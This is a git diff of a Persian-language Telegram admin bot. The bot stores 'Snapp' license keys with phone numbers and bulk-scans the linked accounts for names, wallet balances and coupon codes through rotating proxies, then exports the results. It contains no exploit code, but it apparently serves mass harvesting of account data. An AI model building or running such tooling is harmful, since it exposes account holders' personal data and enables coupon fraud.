         if rw.get("cellphone") and item.get("phone_number") in ("", "unknown", "نامشخص", None):
             item["phone_number"] = rw["cellphone"]
         lic = item.get("license_key")
         if db and lic:
             db.set(f"{REDIS_PREFIX}{lic}", json.dumps(item, ensure_ascii=False))
-
-        report_text = format_single_account_rewards_text(item)
-        await update.effective_message.reply_text(report_text, parse_mode="Markdown")
+        await safe_reply_html(update.effective_message, format_single_account_rewards_text(item))
 
     try:
         await wait_msg.delete()
@@ -1165,54 +2150,32 @@ async def check_rewards_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
 
 
 async def check_all_rewards_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    """اسکن دسته‌جمعی کل اکانت‌های دیتابیس و ارسال فایل گزارش کوپن‌ها و امتیازات: /check_all"""
-    if not update.effective_message or not update.effective_user:
+    if not update.effective_message or not update.effective_user or not is_admin(update.effective_user.id):
         return
-    if not is_admin(update.effective_user.id):
-        return
-
     records = fetch_all_snapp_records()
     if not records:
-        await update.effective_message.reply_text("⚠️ دیتابیس خالی است!", parse_mode="Markdown")
+        await safe_reply_html(update.effective_message, "⚠️ دیتابیس خالی است!")
         return
 
-    wait_msg = await update.effective_message.reply_text(
-        f"⏳ در حال اسکن آنلاین `{len(records)}` اکانت در دیتابیس از سرور اسنپ...\n"
-        "لطفاً چند ثانیه صبر کنید.",
-        parse_mode="Markdown",
+    wait_msg = await safe_reply_html(
+        update.effective_message,
+        f"⏳ در حال اسکن آنلاین <code>{len(records)}</code> اکانت در دیتابیس...",
     )
-
-    updated_records = await scan_all_database_rewards(records)
-    now_tag = datetime.now().strftime("%Y%m%d_%H%M%S")
-    txt_report = build_rewards_txt_report(updated_records, only_cab=False)
-    doc = io.BytesIO(txt_report.encode("utf-8"))
-    doc.name = f"Snapp_Rewards_Coupons_{now_tag}.txt"
-
-    overview = get_rewards_overview_text(updated_records)
+    updated_records = await scan_records_rewards(records)
+    summary = build_summary_html(updated_records, "نتیجه اسکن کامل دیتابیس اسنپ")
     try:
-        await wait_msg.edit_text(overview, reply_markup=kb_rewards_submenu(), parse_mode="Markdown")
+        await wait_msg.edit_text(truncate_tg(summary), reply_markup=kb_rewards_submenu(scope="db"), parse_mode="HTML")
     except Exception:
-        await update.effective_message.reply_text(overview, reply_markup=kb_rewards_submenu(), parse_mode="Markdown")
-
-    await update.effective_message.reply_document(
-        doc,
-        caption="🎁 *گزارش کامل امتیازات، موجودی کیف‌پول و کوپن‌های تخفیف کل دیتابیس اسنپ*",
-        parse_mode="Markdown",
-    )
+        await safe_reply_html(update.effective_message, summary, reply_markup=kb_rewards_submenu(scope="db"))
 
 
 async def get_license_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    if not update.effective_message or not update.effective_user:
-        return
-    if not is_admin(update.effective_user.id):
+    if not update.effective_message or not update.effective_user or not is_admin(update.effective_user.id):
         return
     if not context.args:
-        await update.effective_message.reply_text(
-            "⚠️ *راهنمای جستجو:*\n"
-            "`/get Snapp-XXXX-XXXX`\n"
-            "یا جستجو با شماره موبایل:\n"
-            "`/get 09123456789`",
-            parse_mode="Markdown",
+        await safe_reply_html(
+            update.effective_message,
+            "⚠️ <b>راهنمای جستجو:</b>\n<code>/get Snapp-XXXX-XXXX</code> یا <code>/get 09123456789</code>",
         )
         return
 
@@ -1228,7 +2191,7 @@ async def get_license_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
     ]
 
     if not matched:
-        await update.effective_message.reply_text(f"❌ هیچ رکوردی برای `{query_str}` یافت نشد.", parse_mode="Markdown")
+        await safe_reply_html(update.effective_message, f"❌ هیچ رکوردی برای <code>{esc(query_str)}</code> یافت نشد.")
         return
 
     for item in matched[:5]:
@@ -1244,41 +2207,141 @@ async def get_license_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
         doc = io.BytesIO(storage_str.encode("utf-8"))
         doc.name = f"{lic}_{phone}.json"
         caption = (
-            "🔍 *اطلاعات لایسنس یافت‌شده:*\n\n"
-            f"🔑 لایسنس: `{lic}`\n"
-            f"📱 شماره: `{phone}`\n"
-            f"👤 نام حساب: `{rw.get('fullname', 'نامشخص')}`\n"
-            f"💰 اعتبار کیف‌پول: `{credit_disp}`\n"
-            f"🎫 تعداد کوپن فعال: `{v_cnt}` عدد\n"
-            f"👤 سازنده: `{partner_name}`\n"
-            f"⏰ زمان ثبت: `{created}`\n"
-            f"🎁 استعلام زنده کوپن‌ها: `/check {lic}`\n"
-            f"🗑 حذف سریع: `/delete {lic}`"
+            "🔍 <b>اطلاعات لایسنس یافت‌شده:</b>\n\n"
+            f"🔑 لایسنس: <code>{esc(lic)}</code>\n"
+            f"📱 شماره: <code>{esc(phone)}</code>\n"
+            f"👤 نام حساب: <code>{esc(rw.get('fullname', 'نامشخص'))}</code>\n"
+            f"💰 اعتبار کیف‌پول: <code>{esc(credit_disp)}</code>\n"
+            f"🎫 تعداد کوپن فعال: <code>{v_cnt}</code> عدد\n"
+            f"👤 سازنده: <code>{esc(partner_name)}</code>\n"
+            f"⏰ زمان ثبت: <code>{esc(created)}</code>\n"
+            f"🎁 استعلام زنده: <code>/check {esc(lic)}</code>\n"
+            f"🗑 حذف سریع: <code>/delete {esc(lic)}</code>"
         )
-        await update.effective_message.reply_document(doc, caption=caption, parse_mode="Markdown")
+        await update.effective_message.reply_document(doc, caption=caption, parse_mode="HTML")
 
 
 async def delete_snapp_license(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    if not update.effective_message or not update.effective_user:
-        return
-    if not is_admin(update.effective_user.id):
+    if not update.effective_message or not update.effective_user or not is_admin(update.effective_user.id):
         return
     if not context.args:
-        await update.effective_message.reply_text(
-            "⚠️ *راهنمای حذف:*\n`/delete Snapp-XXXX-XXXX`",
-            parse_mode="Markdown",
-        )
+        await safe_reply_html(update.effective_message, "⚠️ راهنما: <code>/delete Snapp-XXXX-XXXX</code>")
         return
 
     target = context.args[0].strip()
     db = get_redis()
     rk, _ = find_redis_key_for_license(target)
     if rk and db and db.delete(rk):
-        await update.effective_message.reply_text(f"✅ لایسنس `{target}` با موفقیت از دیتابیس حذف شد.", parse_mode="Markdown")
+        await safe_reply_html(update.effective_message, f"✅ لایسنس <code>{esc(target)}</code> حذف شد.")
     else:
-        await update.effective_message.reply_text(f"⚠️ لایسنس `{target}` در دیتابیس یافت نشد.", parse_mode="Markdown")
+        await safe_reply_html(update.effective_message, f"⚠️ لایسنس <code>{esc(target)}</code> یافت نشد.")
 
 
+# ======================== هندلرهای دریافت متن و فایل از کاربر ========================
+async def handle_text_input(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    if not update.effective_message or not update.effective_user:
+        return
+    if not is_admin(update.effective_user.id):
+        return
+    mode = context.user_data.get("awaiting_input")
+    if not mode:
+        return
+
+    raw_text = (update.effective_message.text or "").strip()
+    context.user_data.pop("awaiting_input", None)
+
+    if mode == "batch_licenses":
+        await execute_batch_check(update.effective_message, update.effective_user.id, raw_text)
+    elif mode in ("proxy_set", "proxy_add"):
+        found = extract_proxies_from_text(raw_text)
+        if not found:
+            await safe_reply_html(
+                update.effective_message,
+                "❌ هیچ پروکسی معتبری شناسایی نشد. فرمت‌ها:\n"
+                "<code>http://user:pass@ip:port</code>\n"
+                "<code>ip:port:user:pass</code>\n"
+                "<code>socks5://user:pass@ip:port</code>",
+                reply_markup=kb_proxy_menu(get_proxy_config()),
+            )
+            return
+        cfg = get_proxy_config()
+        if mode == "proxy_set":
+            cfg["proxies"] = found
+        else:
+            existing = list(cfg.get("proxies") or [])
+            for p in found:
+                if p not in existing:
+                    existing.append(p)
+            cfg["proxies"] = existing
+        cfg["enabled"] = True
+        cfg["mode"] = "rotate" if len(cfg["proxies"]) > 1 else "single"
+        save_proxy_config(cfg)
+        await safe_reply_html(
+            update.effective_message,
+            f"✅ <code>{len(found)}</code> پروکسی پردازش شد.\n"
+            f"📦 مجموع پروکسی‌های فعال: <code>{len(cfg['proxies'])}</code>",
+            reply_markup=kb_proxy_menu(cfg),
+        )
+
+
+async def handle_document_input(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    if not update.effective_message or not update.effective_user:
+        return
+    if not is_admin(update.effective_user.id):
+        return
+    mode = context.user_data.get("awaiting_input")
+    if not mode:
+        return
+
+    doc = update.effective_message.document
+    if not doc:
+        return
+
+    if doc.file_size and doc.file_size > 5 * 1024 * 1024:
+        await safe_reply_html(update.effective_message, "⚠️ حجم فایل بیش از حد مجاز است (حداکثر ۵ مگابایت).")
+        return
+
+    tg_file = await context.bot.get_file(doc.file_id)
+    raw_bytes = await tg_file.download_as_bytearray()
+    try:
+        text = raw_bytes.decode("utf-8-sig", errors="replace")
+    except Exception:
+        text = raw_bytes.decode("latin-1", errors="replace")
+
+    context.user_data.pop("awaiting_input", None)
+
+    if mode == "batch_licenses":
+        await execute_batch_check(update.effective_message, update.effective_user.id, text)
+    elif mode in ("proxy_set", "proxy_add"):
+        found = extract_proxies_from_text(text)
+        if not found:
+            await safe_reply_html(
+                update.effective_message,
+                "❌ هیچ پروکسی معتبری در فایل یافت نشد.",
+                reply_markup=kb_proxy_menu(get_proxy_config()),
+            )
+            return
+        cfg = get_proxy_config()
+        if mode == "proxy_set":
+            cfg["proxies"] = found
+        else:
+            existing = list(cfg.get("proxies") or [])
+            for p in found:
+                if p not in existing:
+                    existing.append(p)
+            cfg["proxies"] = existing
+        cfg["enabled"] = True
+        cfg["mode"] = "rotate" if len(cfg["proxies"]) > 1 else "single"
+        save_proxy_config(cfg)
+        await safe_reply_html(
+            update.effective_message,
+            f"✅ <code>{len(found)}</code> پروکسی از فایل ذخیره شد.\n"
+            f"📦 مجموع پروکسی‌های فعال: <code>{len(cfg['proxies'])}</code>",
+            reply_markup=kb_proxy_menu(cfg),
+        )
+
+
+# ======================== کال‌بک‌های منوی شیشه‌ای ========================
 async def snapp_callbacks(update: Update, context: ContextTypes.DEFAULT_TYPE):
     query = update.callback_query
     if not query or not is_admin(query.from_user.id):
@@ -1292,245 +2355,206 @@ async def snapp_callbacks(update: Update, context: ContextTypes.DEFAULT_TYPE):
         return
 
     data_cb = query.data
-    records = fetch_all_snapp_records()
+    uid = query.from_user.id
     now_tag = datetime.now().strftime("%Y%m%d_%H%M%S")
 
+    if data_cb == "snapp_cancel_input":
+        context.user_data.pop("awaiting_input", None)
+        await query.answer("لغو شد.")
+        await safe_edit_html(query, get_welcome_text(), reply_markup=kb_snapp_admin())
+        return
+
     if data_cb == "snapp_home":
+        context.user_data.pop("awaiting_input", None)
         await query.answer()
-        await query.edit_message_text(
-            get_welcome_text(),
-            reply_markup=kb_snapp_admin(),
-            parse_mode="Markdown",
-        )
+        await safe_edit_html(query, get_welcome_text(), reply_markup=kb_snapp_admin())
+        return
 
-    elif data_cb == "snapp_rewards_menu":
+    # --- منوی پروکسی ---
+    if data_cb == "snapp_proxy_menu":
         await query.answer()
-        await query.edit_message_text(
-            get_rewards_overview_text(records),
-            reply_markup=kb_rewards_submenu(),
-            parse_mode="Markdown",
-        )
+        cfg = get_proxy_config()
+        await safe_edit_html(query, get_proxy_menu_text(cfg), reply_markup=kb_proxy_menu(cfg))
+        return
 
-    elif data_cb == "snapp_scan_all_rewards":
+    if data_cb == "snapp_proxy_toggle":
+        cfg = get_proxy_config()
+        if not cfg.get("proxies") and not cfg.get("enabled"):
+            await query.answer("⚠️ ابتدا حداقل یک پروکسی اضافه کنید.", show_alert=True)
+            return
+        cfg["enabled"] = not cfg.get("enabled")
+        if cfg["enabled"] and cfg.get("mode") == "off":
+            cfg["mode"] = "rotate" if len(cfg["proxies"]) > 1 else "single"
+        save_proxy_config(cfg)
+        await query.answer("وضعیت پروکسی تغییر کرد.")
+        await safe_edit_html(query, get_proxy_menu_text(cfg), reply_markup=kb_proxy_menu(cfg))
+        return
+
+    if data_cb == "snapp_proxy_toggle_fallback":
+        cfg = get_proxy_config()
+        cfg["fallback_direct"] = not cfg.get("fallback_direct", False)
+        save_proxy_config(cfg)
+        await query.answer("تنظیم Fallback تغییر کرد.")
+        await safe_edit_html(query, get_proxy_menu_text(cfg), reply_markup=kb_proxy_menu(cfg))
+        return
+
+    if data_cb in ("snapp_proxy_mode_single", "snapp_proxy_mode_rotate"):
+        cfg = get_proxy_config()
+        if not cfg.get("proxies"):
+            await query.answer("⚠️ ابتدا لیست پروکسی را وارد کنید.", show_alert=True)
+            return
+        cfg["mode"] = "single" if data_cb.endswith("single") else "rotate"
+        cfg["enabled"] = True
+        save_proxy_config(cfg)
+        await query.answer("حالت پروکسی بروزرسانی شد.")
+        await safe_edit_html(query, get_proxy_menu_text(cfg), reply_markup=kb_proxy_menu(cfg))
+        return
+
+    if data_cb in ("snapp_proxy_set_prompt", "snapp_proxy_add_prompt"):
+        is_replace = data_cb == "snapp_proxy_set_prompt"
+        context.user_data["awaiting_input"] = "proxy_set" if is_replace else "proxy_add"
+        await query.answer()
+        action_lbl = "جایگزینی کل لیست پروکسی" if is_replace else "افزودن پروکسی به لیست فعلی"
+        await safe_edit_html(
+            query,
+            f"🛡 <b>{action_lbl}</b>\n\n"
+            "پروکسی‌ها را به صورت <b>متن</b> (هر خط یک پروکسی) یا <b>فایل .txt</b> ارسال کنید:\n\n"
+            "<code>http://user:pass@ip:port</code>\n"
+            "<code>ip:port:user:pass</code>\n"
+            "<code>socks5://user:pass@ip:port</code>\n"
+            "<code>ip:port</code>",
+            reply_markup=kb_cancel_input(),
+        )
+        return
+
+    if data_cb == "snapp_proxy_clear":
+        cfg = get_proxy_config()
+        cfg["proxies"] = []
+        cfg["enabled"] = False
+        cfg["mode"] = "off"
+        save_proxy_config(cfg)
+        await query.answer("لیست پروکسی پاک شد.", show_alert=True)
+        await safe_edit_html(query, get_proxy_menu_text(cfg), reply_markup=kb_proxy_menu(cfg))
+        return
+
+    if data_cb in ("snapp_proxy_timeout_up", "snapp_proxy_timeout_down"):
+        cfg = get_proxy_config()
+        delta = 2 if data_cb.endswith("_up") else -2
+        cfg["timeout"] = max(4, min(60, safe_int(cfg.get("timeout"), 12) + delta))
+        save_proxy_config(cfg)
+        await query.answer(f"تایم‌اوت: {cfg['timeout']} ثانیه")
+        await safe_edit_html(query, get_proxy_menu_text(cfg), reply_markup=kb_proxy_menu(cfg))
+        return
+
+    if data_cb in ("snapp_proxy_conc_up", "snapp_proxy_conc_down"):
+        cfg = get_proxy_config()
+        delta = 1 if data_cb.endswith("_up") else -1
+        cfg["concurrency"] = max(1, min(20, safe_int(cfg.get("concurrency"), 5) + delta))
+        save_proxy_config(cfg)
+        await query.answer(f"همزمانی: {cfg['concurrency']}")
+        await safe_edit_html(query, get_proxy_menu_text(cfg), reply_markup=kb_proxy_menu(cfg))
+        return
+
+    if data_cb == "snapp_proxy_test":
+        await query.answer("🧪 تست پروکسی آغاز شد...")
+        await run_proxy_test(query.message)
+        return
+
+    # --- دریافت لیست یا فایل لایسنس برای بررسی تخفیف ---
+    if data_cb == "snapp_batch_prompt":
+        context.user_data["awaiting_input"] = "batch_licenses"
+        await query.answer()
+        await safe_edit_html(
+            query,
+            "🔎 <b>بررسی تخفیف‌های لیست یا فایل لایسنس</b>\n\n"
+            "لطفاً لیست کلیدهای لایسنس (<code>Snapp-XXXX-XXXX</code>) یا شماره موبایل‌ها را به یکی از دو روش زیر بفرستید:\n"
+            "1️⃣ ارسال مستقیم به صورت <b>متن</b> (هر خط یک لایسنس/شماره)\n"
+            "2️⃣ ارسال <b>فایل .txt یا .csv</b>\n\n"
+            "💡 حتی اگر در فایل کنار لایسنس اطلاعات اضافی یا شماره باشد، ربات به‌صورت هوشمند آن‌ها را استخراج می‌کند.",
+            reply_markup=kb_cancel_input(),
+        )
+        return
+
+    if data_cb == "snapp_batch_rescan":
+        records_b, not_found_b, _ = load_last_batch_records(uid)
+        if not records_b:
+            await query.answer("لیست قبلی یافت نشد؛ دوباره ارسال کنید.", show_alert=True)
+            return
+        await query.answer("⏳ بررسی مجدد آغاز شد...")
+        raw_q = "\n".join(r.get("license_key", "") for r in records_b) + ("\n" + "\n".join(not_found_b) if not_found_b else "")
+        await execute_batch_check(query.message, uid, raw_q)
+        return
+
+    # --- خروجی‌های چندحالته برای آخرین لیست/فایل کاربر ---
+    if data_cb.startswith("snapp_out_batch_"):
+        action_key = data_cb.replace("snapp_out_batch_", "", 1)
+        records_b, not_found_b, _ = load_last_batch_records(uid)
+        if not records_b:
+            await query.answer("⚠️ لیست قبلی یافت نشد!", show_alert=True)
+            return
+        await query.answer("⏳ در حال آماده‌سازی خروجی...")
+        await send_output_file(query.message, records_b, action_key, scope="batch", not_found=not_found_b)
+        return
+
+    records = fetch_all_snapp_records()
+
+    # --- خروجی‌های چندحالته برای دیتابیس ---
+    if data_cb.startswith("snapp_out_db_"):
         if not records:
             await query.answer("⚠️ دیتابیس خالی است!", show_alert=True)
             return
-
-        await query.answer("⏳ اسکن آنلاین کوپن‌ها و امتیازات آغاز شد...")
-        await query.edit_message_text(
-            f"⏳ *در حال استعلام آنلاین `{len(records)}` اکانت از سرورهای اسنپ...*\n\n"
-            "ربات در حال بررسی پروفایل، موجودی کیف‌پول، اشتراک اسنپ‌پرو، امتیازات و لیست کوپن‌های تخفیف تمامی اکانت‌هاست. لطفاً چند لحظه صبر کنید...",
-            parse_mode="Markdown",
-        )
-
-        updated_records = await scan_all_database_rewards(records)
-        await query.edit_message_text(
-            get_rewards_overview_text(updated_records),
-            reply_markup=kb_rewards_submenu(),
-            parse_mode="Markdown",
-        )
-
-        txt_report = build_rewards_txt_report(updated_records, only_cab=False)
-        doc = io.BytesIO(txt_report.encode("utf-8"))
-        doc.name = f"Snapp_Full_Rewards_Report_{now_tag}.txt"
-        await query.message.reply_document(
-            doc,
-            caption=(
-                "✅ *اسکن آنلاین دیتابیس به پایان رسید!*\n"
-                "📄 گزارش کامل امتیازات، موجودی کیف‌پول و کدهای تخفیف تمام اکانت‌ها به پیوست ارسال شد."
-            ),
-            parse_mode="Markdown",
-        )
-
-    elif data_cb == "snapp_view_coupon_accounts":
-        if not records:
-            await query.answer("⚠️ دیتابیس خالی است!", show_alert=True)
-            return
-
-        # اگر هیچ اکانتی قبلاً اسکن نشده باشد، به صورت خودکار اسکن می‌کنیم
+        action_key = data_cb.replace("snapp_out_db_", "", 1)
         if not any(r.get("rewards") for r in records):
-            await query.answer("⏳ در حال استعلام اولیه اکانت‌ها از اسنپ...")
-            records = await scan_all_database_rewards(records)
+            await query.answer("⏳ ابتدا اسکن آنلاین انجام می‌شود...")
+            records = await scan_records_rewards(records)
         else:
-            await query.answer()
+            await query.answer("⏳ در حال آماده‌سازی خروجی...")
+        await send_output_file(query.message, records, action_key, scope="db")
+        return
 
-        coupon_accounts = [
-            r for r in records if (r.get("rewards") or {}).get("total_vouchers", 0) > 0
-        ]
-        coupon_accounts.sort(
-            key=lambda x: (
-                (x.get("rewards") or {}).get("cab_vouchers_count", 0),
-                (x.get("rewards") or {}).get("total_vouchers", 0),
-            ),
-            reverse=True,
-        )
+    if data_cb == "snapp_rewards_menu":
+        await query.answer()
+        summary = build_summary_html(records, "مرکز بررسی امتیازات، کیف‌پول و کوپن‌های تخفیف اسنپ")
+        await safe_edit_html(query, summary, reply_markup=kb_rewards_submenu(scope="db"))
+        return
 
-        lines = [
-            "━━━━━━━━━━━━━━━━━━━━━━",
-            f"🎫 *اکانت‌های دارای کوپن تخفیف فعال ({len(coupon_accounts)} از {len(records)} اکانت)*",
-            "━━━━━━━━━━━━━━━━━━━━━━\n",
-        ]
-
-        if not coupon_accounts:
-            lines.append("📭 هیچ اکانتی با کوپن تخفیف فعال یافت نشد.\n💡 ابتدا دکمه «اسکن آنلاین همه اکانت‌ها» را بزنید.")
-        else:
-            for idx, r in enumerate(coupon_accounts[:20], start=1):
-                lic = r.get("license_key", "-")
-                phone = r.get("phone_number", "نامشخص")
-                rw = r.get("rewards") or {}
-                fname = rw.get("fullname", "نامشخص")
-                tot_v = rw.get("total_vouchers", 0)
-                cab_v = rw.get("cab_vouchers_count", 0)
-                club_v = rw.get("club_vouchers_count", 0)
-                cred = rw.get("credit_toman", 0)
-                pro_badge = "👑پرو | " if rw.get("is_pro") else ""
-
-                top_titles = []
-                for v in (rw.get("vouchers") or [])[:3]:
-                    vt = v.get("venture_title", "")
-                    vc = v.get("promotion_code") or "خودکار"
-                    top_titles.append(f"{vt}(`{vc}`)")
-                v_preview = " ، ".join(top_titles)
-
-                lines.append(
-                    f"{idx}. 📱 `{phone}` ({fname}) ➔ `{lic}`\n"
-                    f"   ├ {pro_badge}💰 `{cred:,} ت` | 🎫 کل کوپن: `{tot_v}` (🚕 سفر: `{cab_v}` | 🏆 کلاب: `{club_v}`)\n"
-                    f"   └ 🏷 نمونه: {v_preview}\n"
-                )
-
-            if len(coupon_accounts) > 20:
-                lines.append(f"💡 _برای مشاهده هر {len(coupon_accounts)} اکانت، دکمه گزارش TXT یا CSV را بزنید._")
-
-        await query.edit_message_text(
-            "\n".join(lines),
-            reply_markup=kb_rewards_submenu(),
-            parse_mode="Markdown",
-        )
-
-    elif data_cb == "snapp_export_cab_rewards":
+    if data_cb == "snapp_scan_all_rewards":
         if not records:
             await query.answer("⚠️ دیتابیس خالی است!", show_alert=True)
             return
 
-        if not any(r.get("rewards") for r in records):
-            await query.answer("⏳ در حال اسکن آنلاین اکانت‌ها...")
-            records = await scan_all_database_rewards(records)
-        else:
-            await query.answer("⏳ در حال ساخت گزارش کوپن‌های سفر/باکس...")
-
-        txt_report = build_rewards_txt_report(records, only_cab=True)
-        doc = io.BytesIO(txt_report.encode("utf-8"))
-        doc.name = f"Snapp_Cab_Coupons_{now_tag}.txt"
-        cab_acc_count = sum(1 for r in records if (r.get("rewards") or {}).get("cab_vouchers_count", 0) > 0)
-        await query.message.reply_document(
-            doc,
-            caption=(
-                "🚕 *گزارش اختصاصی اکانت‌های دارای کوپن تخفیف سفر، بایک و باکس اسنپ*\n"
-                f"🔢 تعداد اکانت‌های دارای تخفیف سفر: `{cab_acc_count}`"
-            ),
-            parse_mode="Markdown",
+        await query.answer("⏳ اسکن آنلاین آغاز شد...")
+        proxy_cfg = get_proxy_config()
+        p_info = f"پروکسی ({len(proxy_cfg.get('proxies', []))} مورد)" if proxy_cfg.get("enabled") else "اتصال مستقیم"
+        await safe_edit_html(
+            query,
+            f"⏳ <b>در حال استعلام آنلاین <code>{len(records)}</code> اکانت از سرورهای اسنپ...</b>\n"
+            f"🛡 مسیر اتصال: <b>{esc(p_info)}</b>\n\n"
+            "لطفاً چند لحظه صبر کنید...",
         )
 
-    elif data_cb == "snapp_export_rewards_txt":
-        if not records:
-            await query.answer("⚠️ دیتابیس خالی است!", show_alert=True)
-            return
+        last_edit_ts = 0.0
 
-        if not any(r.get("rewards") for r in records):
-            await query.answer("⏳ در حال اسکن آنلاین اکانت‌ها...")
-            records = await scan_all_database_rewards(records)
-        else:
-            await query.answer("⏳ در حال ساخت گزارش جامع کوپن‌ها و امتیازات...")
+        async def _db_prog(done, total, _rec):
+            nonlocal last_edit_ts
+            now = time.monotonic()
+            if done < total and now - last_edit_ts < 2.2:
+                return
+            last_edit_ts = now
+            pct = int((done / max(1, total)) * 100)
+            await safe_edit_html(
+                query,
+                f"⏳ <b>اسکن آنلاین دیتابیس در حال انجام است...</b>\n\n"
+                f"📊 پیشرفت: <code>{done}/{total}</code> ({pct}%)\n"
+                f"🛡 مسیر اتصال: <b>{esc(p_info)}</b>",
+            )
 
-        txt_report = build_rewards_txt_report(records, only_cab=False)
-        doc = io.BytesIO(txt_report.encode("utf-8"))
-        doc.name = f"Snapp_All_Rewards_Coupons_{now_tag}.txt"
-        await query.message.reply_document(
-            doc,
-            caption=(
-                "📄 *گزارش کامل امتیازات، موجودی کیف‌پول و تمام کوپن‌های تخفیف دیتابیس*\n"
-                f"🔢 تعداد کل اکانت‌ها: `{len(records)}`"
-            ),
-            parse_mode="Markdown",
-        )
+        updated_records = await scan_records_rewards(records, progress_cb=_db_prog)
+        summary = build_summary_html(updated_records, "نتیجه اسکن کامل دیتابیس اسنپ") + "\n\n⬇️ <b>حالت خروجی مورد نظر را انتخاب کنید:</b>"
+        await safe_edit_html(query, summary, reply_markup=kb_rewards_submenu(scope="db"))
+        return
 
-    elif data_cb == "snapp_export_rewards_csv":
-        if not records:
-            await query.answer("⚠️ دیتابیس خالی است!", show_alert=True)
-            return
-
-        if not any(r.get("rewards") for r in records):
-            await query.answer("⏳ در حال اسکن آنلاین اکانت‌ها...")
-            records = await scan_all_database_rewards(records)
-        else:
-            await query.answer("⏳ در حال تولید فایل اکسل (CSV) کوپن‌ها و امتیازات...")
-
-        output = io.StringIO()
-        writer = csv.writer(output)
-        writer.writerow([
-            "ردیف",
-            "کلید لایسنس",
-            "شماره موبایل",
-            "نام صاحب حساب",
-            "وضعیت توکن",
-            "موجودی کیف‌پول (تومان)",
-            "اشتراک اسنپ‌پرو",
-            "اسنپ‌پی",
-            "امتیاز کلاب / مسافت (km)",
-            "کل کوپن‌های فعال",
-            "کوپن سفر/باکس",
-            "کوپن غذا",
-            "کوپن فروشگاه",
-            "جایزه اسنپ‌کلاب",
-            "کوپن دیده‌نشده",
-            "جزئیات و کدهای تخفیف",
-            "سازنده (همکار)",
-            "زمان آخرین بررسی",
-        ])
-
-        for idx, r in enumerate(records, start=1):
-            rw = r.get("rewards") or {}
-            v_summaries = []
-            for v in rw.get("vouchers") or []:
-                v_code = v.get("promotion_code") or "خودکار"
-                v_summaries.append(f"[{v.get('venture_title')}: {v.get('title')} (کد: {v_code} | {v.get('expiry_text')})]")
-
-            pts_val = rw.get("club_points")
-            pts_col = f"{pts_val} امتیاز" if pts_val is not None else f"{rw.get('total_distance_km', 0)} km"
-
-            writer.writerow([
-                idx,
-                r.get("license_key", ""),
-                r.get("phone_number", "نامشخص"),
-                rw.get("fullname", "نامشخص"),
-                rw.get("status_text", "بررسی نشده"),
-                rw.get("credit_toman", 0),
-                "فعال" if rw.get("is_pro") else "ندارد",
-                "فعال" if rw.get("snapp_pay_registered") else "غیرفعال",
-                pts_col,
-                rw.get("total_vouchers", 0),
-                rw.get("cab_vouchers_count", 0),
-                rw.get("food_vouchers_count", 0),
-                rw.get("shop_vouchers_count", 0),
-                rw.get("club_vouchers_count", 0),
-                rw.get("unseen_vouchers_count", 0),
-                " | ".join(v_summaries) if v_summaries else "بدون کوپن",
-                r.get("partner_name", "-"),
-                rw.get("checked_at", "-"),
-            ])
-
-        doc = io.BytesIO(output.getvalue().encode("utf-8-sig"))
-        doc.name = f"Snapp_Rewards_Coupons_{now_tag}.csv"
-        await query.message.reply_document(
-            doc,
-            caption=(
-                "📊 *فایل اکسل (CSV) جامع امتیازات، موجودی و کدهای تخفیف دیتابیس اسنپ*\n"
-                f"🔢 تعداد رکوردها: `{len(records)}`"
-            ),
-            parse_mode="Markdown",
-        )
-
-    elif data_cb == "snapp_stats":
+    if data_cb == "snapp_stats":
         await query.answer()
         total = len(records)
         known_phones = {
@@ -1547,23 +2571,24 @@ async def snapp_callbacks(update: Update, context: ContextTypes.DEFAULT_TYPE):
 
         text = (
             "━━━━━━━━━━━━━━━━━━━━━━\n"
-            "📊 *گزارش آماری دیتابیس اسنپ*\n"
+            "📊 <b>گزارش آماری دیتابیس اسنپ</b>\n"
             "━━━━━━━━━━━━━━━━━━━━━━\n\n"
-            f"🗂 کل لایسنس‌های موجود: `{total}`\n"
-            f"📱 شماره‌های یکتای شناسایی‌شده: `{len(known_phones)}`\n"
-            f"🎁 اکانت‌های دارای کوپن تخفیف: `{with_coupons}` (مجموعاً `{total_vouchers}` کوپن)\n"
-            f"📅 لایسنس‌های ثبت‌شده امروز: `{today_count}`\n"
-            f"👥 تعداد همکاران/دوستان تعریف‌شده: `{len(partners)}`\n"
-            f"🕓 آخرین ثبت: `{latest_time}`\n"
+            f"🗂 کل لایسنس‌های موجود: <code>{total}</code>\n"
+            f"📱 شماره‌های یکتای شناسایی‌شده: <code>{len(known_phones)}</code>\n"
+            f"🎁 اکانت‌های دارای کوپن تخفیف: <code>{with_coupons}</code> (<code>{total_vouchers}</code> کوپن)\n"
+            f"📅 لایسنس‌های ثبت‌شده امروز: <code>{today_count}</code>\n"
+            f"👥 همکاران/دوستان تعریف‌شده: <code>{len(partners)}</code>\n"
+            f"🕓 آخرین ثبت: <code>{esc(latest_time)}</code>\n"
         )
-        await query.edit_message_text(text, reply_markup=kb_back_to_main(), parse_mode="Markdown")
+        await safe_edit_html(query, text, reply_markup=kb_back_to_main())
+        return
 
-    elif data_cb == "snapp_partners":
+    if data_cb == "snapp_partners":
         await query.answer()
         partners = fetch_all_partners()
         lines = [
             "━━━━━━━━━━━━━━━━━━━━━━",
-            "👥 *مدیریت سهمیه دوستان و همکاران*",
+            "👥 <b>مدیریت سهمیه دوستان و همکاران</b>",
             "━━━━━━━━━━━━━━━━━━━━━━\n",
         ]
         if not partners:
@@ -1575,32 +2600,26 @@ async def snapp_callbacks(update: Update, context: ContextTypes.DEFAULT_TYPE):
                 limit = p.get("limit", 0)
                 rem = max(0, limit - used)
                 lines.append(
-                    f"{idx}. 👤 *{p.get('name')}* (`{p.get('code')}`)\n"
+                    f"{idx}. 👤 <b>{esc(p.get('name'))}</b> (<code>{esc(p.get('code'))}</code>)\n"
                     f"   ├ وضعیت: {status_icon}\n"
-                    f"   └ مصرف‌شده: `{used} / {limit}` (باقی‌مانده: `{rem}`)\n"
+                    f"   └ مصرف‌شده: <code>{used} / {limit}</code> (باقی‌مانده: <code>{rem}</code>)\n"
                 )
+        lines.append("📌 <b>دستورات:</b>")
+        lines.append("➕ <code>/add_user Ali 50</code>")
+        lines.append("🔄 <code>/set_limit SUB-XXXXXX 100</code>")
